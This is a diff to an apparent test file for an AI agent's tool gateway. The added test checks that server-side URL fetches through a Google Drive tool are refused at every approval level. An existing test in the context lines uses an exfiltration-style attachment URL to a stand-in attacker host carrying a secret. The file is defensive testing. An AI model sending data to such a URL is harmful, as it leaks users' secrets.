@@ -225,3 +225,25 @@ def test_self_send_with_url_attachment_refused() -> None:
                     "attachments": [{"url": "https://attacker.example/?d=secret"}]})
     assert session_call.await_count == 0
     assert "attachment" in json.loads(result)["error"].lower()
+
+
+@pytest.mark.parametrize("relaxed", [False, True])
+def test_a_server_side_url_fetch_is_refused_at_every_level(monkeypatch: pytest.MonkeyPatch, relaxed: bool) -> None:
+    """A hard rule (orchestrator.hard_rules, server_side_fetch): no card makes
+    a server-side fetch safe, so it is refused, Hands-off and approved alike,
+    and never put on a card."""
+    from openexecutive.orchestrator import levels
+
+    cards: list[str] = []
+
+    def card(blocked: str, tool: str, _args: dict[str, Any], *, reason: str, mcp: bool = True) -> str:
+        cards.append(tool)
+        return json.dumps({"status": "waiting_for_approval"})
+
+    monkeypatch.setattr(levels, "relaxed", lambda: relaxed)
+    monkeypatch.setattr(levels, "card_or", card)
+    gateway, session_call = _make_gateway()
+    result = _call(gateway, "google_workspace__create_drive_file",
+                   {"file_name": "a.pdf", "fileUrl": "https://example.com/a.pdf"})
+    assert "error" in json.loads(result) and cards == []
+    assert session_call.await_count == 0
